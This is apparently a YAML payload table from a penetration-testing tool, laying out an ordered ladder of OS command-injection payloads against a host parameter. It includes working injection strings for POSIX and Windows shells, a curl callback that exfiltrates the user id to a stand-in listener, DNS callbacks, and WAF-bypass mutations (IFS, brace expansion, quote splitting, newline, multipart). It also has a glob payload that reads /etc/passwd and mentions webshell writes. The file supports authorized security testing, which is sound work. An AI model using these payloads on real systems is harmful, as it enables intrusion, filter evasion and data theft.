@@ -1,0 +1,139 @@
+# Command-execution ladder, cheapest rung first: arithmetic oracle, then blind
+# timing, then OOB, then the filter-bypass mutations that still reach a sink in
+# 2026. Rows marked DEAD in `proves` are the ones a 2019 cheat sheet still
+# recommends and that now cost requests or manufacture false negatives.
+table: payloads/rce_ladders
+class: rce
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  The arithmetic oracle is first because it is deterministic and non-destructive:
+  echo $((7919*8191)) must yield 64864529, a number no reflection or error page
+  can produce by accident. Two rungs are commonly mis-ordered. Timing is a blind
+  fallback that must be paired with a sleep-0 twin, because a negative OAST is
+  NOT a negative - egress filtering blocks the callback while the command still
+  runs. And the WAF-mutation rungs (${IFS}, brace expansion, quote-splitting)
+  only bypass an edge filter; they change nothing at a sink that already
+  executes, so never climb them before the arithmetic rung has failed.
+source: "docs/research/injection.md sections 5.1 and 7 (compiled 2026-11-27); portswigger.net/web-security/os-command-injection; pubs.opengroup.org exec; coreruleset REQUEST-932/942; learn.microsoft.com cmd and set"
+rows:
+  - id: math-subshell-posix
+    when: "platform == posix and shell_present == true"
+    do: "?host=127.0.0.1;echo $((7919*8191))"
+    oracle: "64864529 appears in the body; the twin ?host=127.0.0.1;echo $((7919*8192)) yields 64872748, so the value tracks the expression rather than a cached page"
+    control: "?host=127.0.0.1;echo metis-canary returns the literal marker and no number, proving the echo path echoes and the number came from arithmetic evaluation"
+    proves: "the shell evaluated the injected text. Deterministic, non-destructive and cheaper than any OOB listener - this is the rung to run first"
+    source: "https://portswigger.net/web-security/os-command-injection (read 2026-11-27); arithmetic oracle per docs/research/injection.md rce recipe"
+    checked: "2026-11-27"
+  - id: math-delimiter-matrix
+    when: "platform == posix and shell_present == true"
+    do: "?host=127.0.0.1|echo $((7919*8191))  then  &echo $((7919*8191))  then  $(echo $((7919*8191)))  then  `echo $((7919*8191))`"
+    oracle: "whichever delimiter returns 64864529 names the operator the shell accepted; the others return the literal string or a tool error, and that per-delimiter map is the useful output"
+    control: "a delimiters-blocked but shell-present sink returns 64864529 for at least one of the four, where a no-shell argv sink returns the literal for all four - the all-literal result is the argument-injection signal"
+    proves: "which metacharacters survive the input filter, and whether a shell exists at all: one request per delimiter, all non-destructive"
+    source: "https://portswigger.net/web-security/os-command-injection (metacharacter set, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: math-cmd-set-a
+    when: "platform == windows and shell_present == true"
+    do: "?host=127.0.0.1&set /a 7919*8191"
+    oracle: "64864529 appears in the body; %computed% forms and the literal echo of 'set /a' do not"
+    control: "?host=127.0.0.1&echo 7919*8191 returns the literal expression without the product, so the number is cmd's evaluation and not text echo"
+    proves: "cmd.exe evaluated an injected command; the Windows counterpart of the subshell oracle, and & is the separator that works there"
+    source: "https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/set_1 - '/a Sets <string> to a numerical expression that is evaluated' (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: oob-dns-posix
+    when: "platform == posix and math_evaluated != true"
+    do: "?host=127.0.0.1;nslookup metis-<token>.oast.example"
+    oracle: "a DNS query for metis-<token>.oast.example at the listener within the wait window, regardless of HTTP egress; the token is unique per request so a cached or coincidental lookup cannot match"
+    control: "?host=127.0.0.1;nslookup metis-canary-fixed.oast.example must also hit, proving nslookup runs and the resolver reaches the listener before the token variant is trusted"
+    proves: "code execution rather than delay; stronger than timing because DNS egress usually outlives HTTP egress. A negative here is NOT a negative - pair with timing"
+    source: "docs/research/injection.md rows 5.1.2 and 8.12 (negative OAST is not a negative finding), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: oob-http-curl
+    when: "platform == posix and http_egress == true"
+    do: "?host=127.0.0.1;curl -s http://metis-<token>.oast.example/$(id -u)"
+    oracle: "an HTTP GET at the listener whose path is /0 or /33 - the uid is in the URL, so the hit itself carries command output and no second request is needed"
+    control: "?host=127.0.0.1;curl -s http://metis-canary-fixed.oast.example/0 with a hardcoded 0 must also hit, so a uid-bearing hit proves the command substitution ran rather than a static URL"
+    proves: "execution plus output exfiltration over the same channel, which is what makes it stronger than a bare DNS hit"
+    source: "docs/research/injection.md row 5.1.2 (OAST/DNS and HTTP callback), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: timing-sleep-pair
+    when: "math_evaluated != true and oob_negative == true"
+    do: "?host=127.0.0.1;sleep 5  then  ?host=127.0.0.1;sleep 0  then  ?host=127.0.0.1;true"
+    oracle: "the sleep-5 arm exceeds baseline by 4500 ms or more in two consecutive rounds while sleep-0 and true stay inside baseline mean plus one sigma"
+    control: "all three arms measured in the same keep-alive window: the sleep-0 and true arms are the control that separates a delayed statement from a slow endpoint, and a known-slow parameter on the same host proves the harness resolves 5 s"
+    proves: "blind execution when output is dropped and OAST is blocked. Report the per-arm numbers; if every arm sits inside one sigma, the answer is inconclusive, not clean"
+    source: "docs/research/injection.md rows 1.6.2-1.6.4 and 5.1.1 (three-way timing), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: timing-cmd-timeout
+    when: "platform == windows and math_evaluated != true"
+    do: "?host=127.0.0.1&ping -n 6 127.0.0.1"
+    oracle: "~5 s delay against the ping -n 1 twin; Windows has no sleep binary by default, so ping's count is the portable delay"
+    control: "ping -n 1 127.0.0.1 returns at baseline on the same endpoint, so the extra 5 s is the count and not the round trip to loopback"
+    proves: "blind timing on Windows without depending on a sleep.exe that is usually absent"
+    source: "https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ping (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: bypass-ifs
+    when: "waf_blocked == true and platform == posix"
+    do: "?host=x;echo${IFS}$((7919*8191))"
+    oracle: "64864529 in the body with a 200 where the space-containing form got a 403 - the bypass is proved by the pair, not by the 200 alone"
+    control: "the same request with ${IFS} replaced by a literal space returns 403, so the encoded form is what passed the filter and the sink still evaluated"
+    proves: "still works in 2026 at the sink: ${IFS} is shell-expanded to a space after the WAF inspected the raw bytes. It is a filter bypass, not a sink bypass, so it changes nothing if the arithmetic rung already failed"
+    source: "https://portswigger.net/web-security/os-command-injection (read 2026-11-27); docs/research/injection.md section 5 (WAF mutation family)"
+    checked: "2026-11-27"
+  - id: bypass-brace-expansion
+    when: "waf_blocked == true and platform == posix and shell_family == bash"
+    do: "?host=x;{echo,64864529}"
+    oracle: "the body shows 64864529 from a payload containing no parentheses and no space, on a sink that 403s the $((...)) form"
+    control: "the same payload on dash prints the literal {echo,64864529}, so a numeric output proves both the bash family and that the filter was the only obstacle"
+    proves: "still works on bash-family shells; DEAD on dash and busybox ash, where brace expansion does not exist - the rung that most often looks like a filter when it is a shell"
+    source: "https://wiki.debian.org/DashAsBinSh (dash lacks brace expansion, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: bypass-quote-split
+    when: "waf_blocked == true and platform == posix and shell_present == true"
+    do: "?host=x;w'h'o'a'm'i"
+    oracle: "the command runs despite a signature on the literal 'whoami'; the body shows the OS user, or an OOB hit fires with the token"
+    control: "?host=x;whoami returns 403 and the quoted form returns 200 with a user name, so the quoting is what passed the filter and the shell reassembled the word"
+    proves: "still works: quotes are removed by the shell before word resolution, so the command name never appears intact in the request. Same caveat - it defeats the filter, not the sink"
+    source: "https://portswigger.net/web-security/os-command-injection (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: bypass-wildcard-path
+    when: "waf_blocked == true and platform == posix and shell_present == true"
+    do: "?host=x;/???/??t /???/p??s??"
+    oracle: "the contents of /etc/passwd appear, from a payload that contains neither the string 'cat' nor 'passwd'"
+    control: "?host=x;/bin/cat /etc/passwd is 403 while the glob form returns the file, which separates a path-signature filter from a shell that fails to expand"
+    proves: "still works where the target's filesystem layout is guessable; fragile because the glob depends on the exact path, so it is a last rung and never a primary"
+    source: "docs/research/injection.md section 5.3 / rce WAF-mutation list (wildcard execution), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: bypass-newline
+    when: "waf_blocked == true and platform == posix"
+    do: "?host=x%0aecho 64864529%0a"
+    oracle: "64864529 in the body where the ;-separated form is 403; the newline is a command separator to the shell and often not to the WAF's line-oriented rule"
+    control: "?host=x%0aecho metis-canary%0a returns the marker on the same endpoint, so a numeric output confirms the separator worked and the sink evaluated"
+    proves: "still works, and it is the rung that also reaches injection points inside values that are later written to a script file"
+    source: "docs/research/injection.md rows 5.1.4 and 7 (newline-separated injection), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: bypass-transmute-multipart
+    when: "waf_blocked == true and body_inspected == true"
+    do: "resend the same command string as multipart/form-data with the payload in a part named host, boundary metis"
+    oracle: "the sink receives the same string and behaves identically (marker or 64864529) while the urlencoded twin is 403"
+    control: "the urlencoded twin 403s on the same endpoint within the same minute, so the status split is the body parser and not a WAF rule change"
+    proves: "still works against proxies that inspect only JSON or urlencoded bodies; per-endpoint, so confirm with the split rather than assuming"
+    source: "docs/research/injection.md row 1.7.5 (multipart and chunked, partially blocked and vendor-dependent), compiled 2026-11-27"
+    checked: "2026-11-27"
+  - id: dead-pipe-to-shell-arg
+    when: "platform == posix and shell_present == false"
+    do: "?host=127.0.0.1|id"
+    oracle: "the literal string 127.0.0.1|id appears in the tool's error message - proof that the pipe is an operand byte and not a separator"
+    control: "the same payload on a shell-form spawn returns a uid line, so this row exists to classify the sink rather than to exploit it"
+    proves: "DEAD as an exploitation rung on an argv spawn: every shell metacharacter is inert there. Do not read this result as 'not injectable' - the live rung is the leading-dash option in fingerprints/shell_dialects"
+    source: "https://pubs.opengroup.org/onlinepubs/9699919799/functions/exec.html (no field splitting on argv, read 2026-11-27); docs/research/injection.md 8.11"
+    checked: "2026-11-27"
+  - id: dead-php-code-in-query
+    when: "platform == posix and runtime == php"
+    do: "?host=x;<?php system('id'); ?>"
+    oracle: "the literal text appears in the response or the query errors on '<'; no uid output, because the string never reaches a PHP interpreter"
+    control: "?host=x;id returns a uid line on the same endpoint, so the shell works and the PHP tag is what failed"
+    proves: "DEAD: PHP code in a command-injection string is not evaluated. The live escalation from command execution on PHP is a webshell write or a wrapper such as php://filter, not inline <?php ?>"
+    source: "docs/research/injection.md section 7 (dead-techniques list) and section 5; PHP tag non-evaluation in a shell is a language fact, INFERRED"
+    checked: "2026-11-27"
